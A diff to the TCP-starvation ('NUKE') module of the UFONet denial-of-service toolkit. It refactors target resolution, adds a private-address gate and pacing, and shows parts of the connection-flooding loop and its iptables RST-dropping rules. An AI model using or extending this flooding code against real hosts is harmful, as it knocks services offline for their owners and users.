@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, socket, select, os, time, ipaddress, subprocess
 from urllib.parse import urlparse
@@ -33,7 +34,8 @@ def _valid_ipv4(ip):
     except Exception:
         return False
 
-def nukeize(ip, port, rounds):
+def nukeize(ip, port, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     if not _valid_ipv4(ip):
         print("[Error] [AI] [NUKE] Target did not resolve to an IPv4 -> [Aborting!]")
         return
@@ -65,6 +67,7 @@ def nukeize(ip, port, rounds):
             rules=True
             epoll = select.epoll()
         for x in range (0, rounds):
+            cfg.pace()
             try:
                 n=n+1
                 s = connect(ip, port)
@@ -92,23 +95,13 @@ def nukeize(ip, port, rounds):
             _iptables("-D", "RST", ip, port)
 
 class NUKE(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] TCP Starvation (NUKE) is ready to fire: [" , rounds, "nukes ]")
         target, port = target_host_port(target)
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A") # A record
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [NUKE] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [NUKE] " + str(_gate))
             return
-        nukeize(ip, port, rounds) # attack with NUKE using threading
+        nukeize(ip, port, rounds, cfg) # attack with NUKE using threading
